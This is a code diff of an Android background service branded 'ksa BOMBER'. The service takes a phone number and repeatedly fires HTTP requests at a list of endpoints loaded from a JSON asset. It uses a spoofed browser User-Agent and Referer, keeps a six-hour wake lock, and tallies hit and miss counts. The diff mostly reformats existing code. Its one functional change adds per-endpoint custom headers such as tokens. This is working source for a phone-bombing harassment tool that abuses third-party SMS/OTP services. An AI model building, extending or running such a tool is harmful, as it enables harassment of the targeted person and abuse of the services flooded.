@@ -20,6 +20,7 @@ import java.net.HttpURLConnection;
 import java.net.URL;
 import java.nio.charset.StandardCharsets;
 import java.util.ArrayList;
+import java.util.Iterator;
 import java.util.List;
 import java.util.Locale;
 import java.util.concurrent.ExecutorService;
@@ -74,6 +75,7 @@ public class BomberService extends Service {
     @Override
     public void onCreate() {
         super.onCreate();
+
         executor = Executors.newSingleThreadExecutor();
         createNotificationChannel();
     }
@@ -114,7 +116,9 @@ public class BomberService extends Service {
 
             acquireWakeLock();
 
-            executor.execute(() -> runLoop(phone, category, delay));
+            executor.execute(() ->
+                    runLoop(phone, category, delay)
+            );
         }
 
         return START_NOT_STICKY;
@@ -122,7 +126,8 @@ public class BomberService extends Service {
 
     private void runLoop(String phone, String category, int delay) {
         try {
-            List<Endpoint> endpoints = loadEndpoints(category);
+            List<Endpoint> endpoints =
+                    loadEndpoints(category);
 
             if (endpoints.isEmpty()) {
                 return;
@@ -151,15 +156,23 @@ public class BomberService extends Service {
 
                 if (sent == 1 || sent % 10 == 0) {
                     updateNotification(
-                            sent + " sent · " + hits + " hit · "
+                            sent + " sent · "
+                                    + hits + " hit · "
                                     + misses + " miss"
                     );
                 }
 
-                if (stopRequested) break;
+                if (stopRequested) {
+                    break;
+                }
 
                 try {
-                    Thread.sleep(Math.max(80, Math.min(delay, 1500)));
+                    Thread.sleep(
+                            Math.max(
+                                    80,
+                                    Math.min(delay, 1500)
+                            )
+                    );
                 } catch (InterruptedException interrupted) {
                     Thread.currentThread().interrupt();
                     break;
@@ -171,8 +184,12 @@ public class BomberService extends Service {
         }
     }
 
-    private List<Endpoint> loadEndpoints(String category) throws Exception {
-        JSONArray array = new JSONArray(readAsset("endpoints.json"));
+    private List<Endpoint> loadEndpoints(String category)
+            throws Exception {
+
+        JSONArray array =
+                new JSONArray(readAsset("endpoints.json"));
+
         List<Endpoint> result = new ArrayList<>();
 
         for (int i = 0; i < array.length(); i++) {
@@ -189,21 +206,44 @@ public class BomberService extends Service {
 
             String url = object.optString("url", "");
 
-            if (url.isEmpty()) continue;
+            if (url.isEmpty()) {
+                continue;
+            }
 
             Endpoint endpoint = new Endpoint();
+
             endpoint.name = object.optString(
                     "name",
                     "Node " + (i + 1)
             );
+
             endpoint.url = url;
+
             endpoint.method = object.optString(
                     "method",
                     "GET"
             ).toUpperCase(Locale.US);
-            endpoint.contentType = object.optString("ctype", "");
-            endpoint.body = object.optString("body", "");
-            endpoint.referer = object.optString("referer", "");
+
+            endpoint.contentType =
+                    object.optString("ctype", "");
+
+            endpoint.body =
+                    object.optString("body", "");
+
+            endpoint.referer =
+                    object.optString("referer", "");
+
+            /*
+             * Custom headers support:
+             *
+             * "headers": {
+             *     "token": "value",
+             *     "source": "2",
+             *     "User-Agent": "value"
+             * }
+             */
+            endpoint.headers =
+                    object.optJSONObject("headers");
 
             result.add(endpoint);
         }
@@ -230,9 +270,11 @@ public class BomberService extends Service {
 
             connection.setRequestProperty(
                     "User-Agent",
-                    "Mozilla/5.0 (Linux; Android 13) " +
-                            "AppleWebKit/537.36 (KHTML, like Gecko) " +
-                            "Chrome/120.0.0.0 Mobile Safari/537.36"
+                    "Mozilla/5.0 (Linux; Android 13) "
+                            + "AppleWebKit/537.36 "
+                            + "(KHTML, like Gecko) "
+                            + "Chrome/120.0.0.0 "
+                            + "Mobile Safari/537.36"
             );
 
             connection.setRequestProperty(
@@ -250,6 +292,25 @@ public class BomberService extends Service {
                         "Referer",
                         endpoint.referer
                 );
+            }
+
+            /*
+             * Apply endpoint-specific headers.
+             * These override default headers with the same name.
+             */
+            if (endpoint.headers != null) {
+                Iterator<String> keys =
+                        endpoint.headers.keys();
+
+                while (keys.hasNext()) {
+                    String key = keys.next();
+                    String value =
+                            endpoint.headers.optString(key, "");
+
+                    if (!key.isEmpty()) {
+                        connection.setRequestProperty(key, value);
+                    }
+                }
             }
 
             boolean canHaveBody =
@@ -270,20 +331,26 @@ public class BomberService extends Service {
                                 : endpoint.contentType;
 
                 connection.setDoOutput(true);
+
                 connection.setRequestProperty(
                         "Content-Type",
                         contentType
                 );
-                connection.setFixedLengthStreamingMode(data.length);
+
+                connection.setFixedLengthStreamingMode(
+                        data.length
+                );
 
                 try (OutputStream output =
                              connection.getOutputStream()) {
+
                     output.write(data);
                     output.flush();
                 }
             }
 
-            int responseCode = connection.getResponseCode();
+            int responseCode =
+                    connection.getResponseCode();
 
             try {
                 InputStream stream = responseCode >= 400
@@ -296,7 +363,9 @@ public class BomberService extends Service {
             } catch (Exception ignored) {
             }
 
-            return responseCode >= 200 && responseCode < 400;
+            return responseCode >= 200
+                    && responseCode < 400;
+
         } catch (Exception e) {
             return false;
         } finally {
@@ -378,7 +447,9 @@ public class BomberService extends Service {
                     );
 
             NotificationManager manager =
-                    getSystemService(NotificationManager.class);
+                    getSystemService(
+                            NotificationManager.class
+                    );
 
             if (manager != null) {
                 manager.createNotificationChannel(channel);
@@ -402,7 +473,10 @@ public class BomberService extends Service {
         Notification.Builder builder;
 
         if (Build.VERSION.SDK_INT >= 26) {
-            builder = new Notification.Builder(this, CHANNEL_ID);
+            builder = new Notification.Builder(
+                    this,
+                    CHANNEL_ID
+            );
         } else {
             builder = new Notification.Builder(this);
         }
@@ -410,7 +484,9 @@ public class BomberService extends Service {
         return builder
                 .setContentTitle("ksa BOMBER")
                 .setContentText(text)
-                .setSmallIcon(android.R.drawable.stat_notify_sync)
+                .setSmallIcon(
+                        android.R.drawable.stat_notify_sync
+                )
                 .setContentIntent(pendingIntent)
                 .setOngoing(true)
                 .setOnlyAlertOnce(true)
@@ -421,7 +497,9 @@ public class BomberService extends Service {
         try {
             NotificationManager manager =
                     (NotificationManager)
-                            getSystemService(NOTIFICATION_SERVICE);
+                            getSystemService(
+                                    NOTIFICATION_SERVICE
+                            );
 
             if (manager != null) {
                 manager.notify(
@@ -444,8 +522,11 @@ public class BomberService extends Service {
                         PowerManager.PARTIAL_WAKE_LOCK,
                         "ksa:BomberEngine"
                 );
+
                 wakeLock.setReferenceCounted(false);
-                wakeLock.acquire(6 * 60 * 60 * 1000L);
+                wakeLock.acquire(
+                        6 * 60 * 60 * 1000L
+                );
             }
         } catch (Exception ignored) {
         }
@@ -488,5 +569,6 @@ public class BomberService extends Service {
         String contentType;
         String body;
         String referer;
+        JSONObject headers;
     }
 }
